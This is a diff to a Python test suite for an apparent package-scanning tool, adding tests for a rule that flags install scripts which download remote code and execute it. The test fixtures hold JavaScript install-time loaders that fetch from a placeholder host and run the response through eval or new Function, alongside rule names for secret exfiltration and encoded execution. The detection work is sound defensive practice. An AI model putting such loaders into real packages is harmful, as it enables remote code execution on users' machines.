@@ -429,9 +429,41 @@ def test_final_rules_are_review_only_and_retired_signals_are_absent():
     assert set(result) == {
         "R_download_exec", "R_secret_send", "R_new_gyp_command_exec",
         "R_install_second_stage_process", "R_install_encoded_file_exec",
-        "R_install_native_loader", "R_diff_obfuscation",
+        "R_install_native_loader", "R_install_remote_code_exec",
+        "R_diff_obfuscation",
     }
     assert all(item.disposition == "review" for item in result.values())
+
+
+def test_install_remote_code_exec_requires_new_response_to_execution_flow():
+    old = package("sample", "1.0.0", "echo ready")
+    new = package("sample", "1.0.1", "node loader.js")
+    new["loader.js"] = (
+        b"require('https').get('https://example.test/stage', async res => {"
+        b"let body=''; for await (const chunk of res) body += chunk; "
+        b"new Function('require',body)(require); },);"
+    )
+    assert findings(old, new)["R_install_remote_code_exec"].status == "hit"
+    assert findings(new, new)["R_install_remote_code_exec"].status == "no_hit"
+    unchanged_flow = {**new, "package.json": package("sample", "1.0.2", "node loader.js")["package.json"]}
+    assert findings(new, unchanged_flow)["R_install_remote_code_exec"].status == "no_hit"
+    changed_source = {**unchanged_flow, "loader.js": new["loader.js"].replace(b"example.test", b"other.test")}
+    assert findings(new, changed_source)["R_install_remote_code_exec"].status == "hit"
+
+
+def test_install_remote_code_exec_rejects_disconnected_and_documented_calls():
+    old = package("sample", "1.0.0", "echo ready")
+    new = package("sample", "1.0.1", "node loader.js")
+    candidates = (
+        b"// require('https').get('https://x', async res => {let body=''; for await(const chunk of res) body+=chunk;eval(body)});",
+        b"const note=\"require('https').get('https://x', async res => {let body=''; for await(const chunk of res) body+=chunk;eval(body)})\";",
+        b"require('https').get('https://x', async res => {let body=''; for await(const chunk of res) body+=chunk; JSON.parse(body)});",
+        b"require('https').get('https://x', async res => {let body=''; for await(const chunk of res) body+=chunk; eval('local')});",
+        b"require('https').get('https://x', async res => {let body=''; for await(const chunk of res) body+=chunk});"
+        b"require('https').get('https://y', async res => {let body='local'; eval(body)});",
+    )
+    for source in candidates:
+        assert findings(old, {**new, "loader.js": source})["R_install_remote_code_exec"].status == "no_hit"
 
 
 def test_install_chain_ignores_comment_and_documentation_string_calls():
